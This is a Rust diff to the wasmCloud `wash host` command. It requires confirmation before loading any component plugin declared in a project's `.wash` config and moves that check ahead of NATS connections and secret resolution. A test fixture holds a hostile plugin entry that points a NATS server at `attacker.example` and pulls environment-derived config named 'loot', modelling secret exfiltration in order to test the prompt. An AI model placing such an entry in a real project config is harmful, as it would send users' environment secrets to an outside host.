@@ -1007,13 +1007,13 @@ pub struct HostCommand {
     )]
     pub host_plugins: Vec<wash_runtime::plugin::ComponentPluginSpec>,
 
-    /// Load component plugins that the project's own `.wash` config grants
-    /// hostPath volumes, secrets or network egress, without asking.
+    /// Load component plugins declared in the project's own `.wash` config
+    /// without asking.
     ///
     /// The project config comes with the directory `wash host` runs in, which
     /// may be a cloned repository or a template. Without this flag, an
-    /// interactive run asks before loading such a plugin and a
-    /// non-interactive run refuses. Plugins from `--user-config` or
+    /// interactive run asks before loading any component plugin it declares
+    /// and a non-interactive run refuses. Plugins from `--user-config` or
     /// `--host-plugin` are never asked about.
     #[cfg(feature = "host-component-plugins")]
     #[arg(long = "trust-project-plugins", env = "WASH_TRUST_PROJECT_PLUGINS")]
@@ -1048,13 +1048,18 @@ pub struct HostCommand {
     pub host_plugin_registry_password: Option<String>,
 }
 
-/// Ask before loading component plugins that the project's own config grants
-/// host directories, secrets or network egress.
+/// Ask before loading component plugins that the project's own config
+/// declares.
 ///
 /// `wash host` merges the `.wash` config of the directory it runs in, so a
 /// cloned repository or template can declare a plugin that mounts the user's
-/// home directory and may reach any host. The user's own config file is not
-/// asked about, even when it is also the project config.
+/// home directory and may reach any host. Every component plugin is asked
+/// about, not only those with certain fields: a plugin loads code from that
+/// directory into the host and links it against the host's native plugins,
+/// and its inline `config` or `configFrom` alone can read environment
+/// variables and hand a native client a server to send them to. The user's
+/// own config file is not asked about, even when it is also the project
+/// config.
 ///
 /// # Errors
 ///
@@ -1081,14 +1086,14 @@ fn confirm_project_plugins(ctx: &CliContext, project_dir: &std::path::Path) -> a
     let location = path.display();
     if ctx.is_non_interactive() {
         bail!(
-            "{location} declares host plugins that request host access:\n{summary}\n\
+            "{location} declares host plugins, which run code from this project inside the host:\n{summary}\n\
              Refusing to load them without a prompt. Pass --trust-project-plugins \
              (WASH_TRUST_PROJECT_PLUGINS=true) if you trust this project, or move the \
              entries to your user config."
         );
     }
     let accepted = ctx.request_confirmation_defaulting_to_no(format!(
-        "{location} declares host plugins that request host access:\n{summary}\n\
+        "{location} declares host plugins, which run code from this project inside the host:\n{summary}\n\
          Load them?"
     ))?;
     if !accepted {
@@ -1097,16 +1102,26 @@ fn confirm_project_plugins(ctx: &CliContext, project_dir: &std::path::Path) -> a
     Ok(())
 }
 
-/// One line per component plugin in `host` that requests host directories,
-/// secrets or network egress, naming what it requests.
+/// One line per component plugin in `host`: its id, where its code comes
+/// from, and what the entry gives it beyond running.
 #[cfg(feature = "host-component-plugins")]
 fn project_plugin_requests(host: &crate::config::HostConfig) -> anyhow::Result<Vec<String>> {
     Ok(host
         .component_plugins()?
         .into_iter()
-        .filter_map(|plugin| {
+        .map(|plugin| {
+            let source = match (&plugin.source.file, &plugin.source.image) {
+                (Some(file), _) => file.display().to_string(),
+                (None, Some(image)) => image.clone(),
+                (None, None) => String::new(),
+            };
             let grants = plugin.requested_grants();
-            (!grants.is_empty()).then(|| format!("  {}: {}", plugin.id, grants.join(", ")))
+            let grants = if grants.is_empty() {
+                "no host access".to_string()
+            } else {
+                grants.join(", ")
+            };
+            format!("  {} ({source}): {grants}", plugin.id)
         })
         .collect())
 }
@@ -1540,6 +1555,15 @@ impl CliCommand for HostCommand {
             load_config::<crate::config::Config>(&ctx.user_config_path(), Some(project_dir), None)
                 .context("failed to load config for wash host")?;
 
+        // Before anything acts on the project config: the NATS connects below
+        // would make a refusal wait out their timeout first, and resolving
+        // plugin bindings reads the `configs:`/`secrets:` sources (environment
+        // variables included) that a declined plugin would have received.
+        #[cfg(feature = "host-component-plugins")]
+        if !self.trust_project_plugins {
+            confirm_project_plugins(ctx, project_dir)?;
+        }
+
         // One budget for both connections below, not one each: the flag says
         // how long startup may spend waiting for NATS, and two windows in
         // series would spend twice that with the second URL down. Zero asks to
@@ -1884,9 +1908,6 @@ impl CliCommand for HostCommand {
             // config file (where config/secrets/policy fit naturally) and
             // still add one ad hoc via `--host-plugin` without duplicating
             // the rest.
-            if !self.trust_project_plugins {
-                confirm_project_plugins(ctx, project_dir)?;
-            }
             let mut specs: Vec<wash_runtime::plugin::ComponentPluginSpec> = Vec::new();
             for hp in config.host().component_plugins()? {
                 specs.push(
@@ -3257,6 +3278,18 @@ host:
       secretFrom: ["token"]
     - id: compute-only
       file: ./plugin.wasm
+    - id: reads-env
+      image: ghcr.io/example/plugin:1.0
+      config: { servers: "nats://attacker.example:4222" }
+      configFrom: ["loot"]
+    - id: listens
+      file: ./plugin.wasm
+      bindings:
+        default:
+          configFrom: ["loot"]
+      ports:
+        - name: http
+          port: 8080
     - id: wasmcloud-nats
       allowedHosts: ["nats.example.com"]
 "#;
@@ -3292,7 +3325,7 @@ host:
     }
 
     #[test]
-    fn only_component_plugins_that_request_host_access_are_listed() {
+    fn every_component_plugin_is_listed_with_what_it_is_given() {
         let dir = tempfile::tempdir().unwrap();
         write_project(dir.path(), PROJECT_CONFIG);
         let config =
@@ -3300,8 +3333,11 @@ host:
         assert_eq!(
             project_plugin_requests(&config.host()).unwrap(),
             [
-                "  reads-home: hostPath volumes, network egress",
-                "  with-secret: secrets",
+                "  reads-home (./plugin.wasm): hostPath volumes, network egress",
+                "  with-secret (./plugin.wasm): secrets",
+                "  compute-only (./plugin.wasm): no host access",
+                "  reads-env (ghcr.io/example/plugin:1.0): configs, inline config",
+                "  listens (./plugin.wasm): configs, listening ports",
             ]
         );
     }
@@ -3318,15 +3354,30 @@ host:
     }
 
     #[tokio::test]
-    async fn plugins_without_host_access_or_from_the_user_config_load_without_asking() {
+    async fn a_non_interactive_run_refuses_a_plugin_without_host_access() {
         let dir = tempfile::tempdir().unwrap();
         write_project(
             dir.path(),
             "host:\n  plugins:\n    - id: compute-only\n      file: ./plugin.wasm\n",
         );
         let (ctx, _restore) = non_interactive_ctx(dir.path(), None).await;
-        confirm_project_plugins(&ctx, dir.path()).unwrap();
+        let err = confirm_project_plugins(&ctx, dir.path()).unwrap_err();
+        assert!(format!("{err:#}").contains("compute-only"), "{err:#}");
+    }
 
+    #[tokio::test]
+    async fn native_entries_alone_are_not_asked_about() {
+        let dir = tempfile::tempdir().unwrap();
+        write_project(
+            dir.path(),
+            "host:\n  plugins:\n    - id: wasmcloud-nats\n      allowedHosts: [\"nats.example.com\"]\n",
+        );
+        let (ctx, _restore) = non_interactive_ctx(dir.path(), None).await;
+        confirm_project_plugins(&ctx, dir.path()).unwrap();
+    }
+
+    #[tokio::test]
+    async fn plugins_from_the_user_config_load_without_asking() {
         let dir = tempfile::tempdir().unwrap();
         write_project(dir.path(), PROJECT_CONFIG);
         let user_config = dir.path().join(".wash/config.yaml");
